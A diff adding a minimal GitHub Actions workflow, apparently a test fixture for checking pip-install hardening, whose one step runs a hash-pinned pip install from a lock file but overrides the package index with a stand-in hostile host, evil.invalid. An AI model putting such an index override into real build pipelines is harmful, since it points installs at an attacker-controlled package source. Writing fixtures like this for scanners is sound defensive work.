@@ -1,0 +1,11 @@
+# An index option on the hashed pip form
+name: p
+on: push
+permissions: {}
+jobs:
+  j:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          umask 022
+          python -P -m pip install --require-hashes --no-deps --only-binary :all: -r tests/hosted-dev.lock --index-url https://evil.invalid/simple
